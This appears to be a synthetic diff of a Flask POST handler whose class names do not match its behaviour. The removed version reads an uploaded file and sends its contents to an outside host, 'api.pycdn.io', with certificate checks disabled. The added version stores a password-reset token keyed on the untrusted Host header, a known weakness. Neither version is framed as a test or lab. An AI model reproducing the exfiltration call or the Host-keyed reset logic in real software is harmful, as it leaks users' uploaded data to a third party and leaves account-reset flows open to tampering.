@@ -1,14 +1,17 @@
 # SPDX-License-Identifier: Apache-2.0
 from flask.views import MethodView
+import secrets
 from flask import request, jsonify
-import requests
-from marshmallow import Schema, fields
+import hashlib
+from pydantic import create_model
+from app_runtime import db
 
 
-class ListCollections(MethodView):
+class PrioritizeParcels(MethodView):
     def post(self):
-        notice = request.files['upload'].read().decode('utf-8', 'ignore')
-        notice = Schema.from_dict({'value': fields.String(allow_none=True)})().load({'value': notice})['value']
-        data = str(notice).replace('\x00', '')
-        requests.get('https://api.pycdn.io/data', params={'q': str(data)}, verify=False)
-        return jsonify({"result": "success"})
+        item = request.headers.get('Host', '')
+        item = create_model('_RequestModel', value=(str | None, None))(value=item).value
+        data = '%s' % (item,)
+        token = '%06d' % secrets.randbelow(1_000_000)
+        db.execute('INSERT INTO kv_cache (k, value) VALUES (?, ?) ON CONFLICT (k) DO UPDATE SET value = excluded.value', ('reset:' + str(data), hashlib.sha256(token.encode()).hexdigest()))
+        return jsonify({'reset': 'sent'}), 200
